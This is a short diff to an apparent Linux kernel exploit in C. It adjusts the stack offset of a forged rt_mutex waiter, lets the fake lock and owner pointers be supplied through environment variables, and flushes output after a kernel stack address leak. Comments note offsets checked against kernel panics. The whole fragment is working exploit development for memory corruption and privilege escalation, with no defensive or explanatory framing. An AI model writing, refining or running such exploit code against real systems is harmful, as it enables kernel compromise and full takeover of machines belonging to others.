@@ -1523,7 +1523,7 @@ static void stamp_waiter(void)
      *     waiter+0x38(waiter.lock=假锁) ← fs 0x40
      */
     if (getenv("G12_SR")) {
-        unsigned long waiter = g_stack_base + 0x3c38UL;
+        unsigned long waiter = g_stack_base + 0x3b18UL;  /* ★A159: 三份 KP 交叉验证 (x4-sp_base) */
         unsigned long flk = waiter + 0x10UL;
         unsigned char fs2[3*64];
         struct timeval tv2 = {0, 0};
@@ -1533,7 +1533,8 @@ static void stamp_waiter(void)
         *(unsigned long *)(fs2 + 0x10) = 0;                                  /* rb_leftmost */
         *(unsigned long *)(fs2 + 0x20) = getenv("G12_SR_OWNER")
             ? (unsigned long)strtoull(getenv("G12_SR_OWNER"), NULL, 0) : 0UL; /* owner */
-        *(unsigned long *)(fs2 + 0x40) = flk;                                /* waiter->lock */
+        *(unsigned long *)(fs2 + 0x40) = getenv("G12_SR_LOCK")
+            ? (unsigned long)strtoull(getenv("G12_SR_LOCK"), NULL, 0) : flk;  /* waiter->lock */
         printf("[sr] waiter=%#lx fakelock=%#lx owner=%#lx\n", waiter, flk,
                (unsigned long)*(unsigned long *)(fs2 + 0x20));
         fflush(stdout);
@@ -2034,6 +2035,7 @@ static void leak_own_stack(void)
     if (!best || bestc < 3) { printf("[!] W stack leak failed (best=%#lx votes=%d)\n", best, bestc); return; }
     g_stack_base = best; g_e_est = best + 0x3c38;
     printf("[+] W stack: base=%#lx votes=%d waiter=%#lx\n", best, bestc, g_e_est);
+    fflush(stdout);
 }
 
 static void *w_thr(void *a)
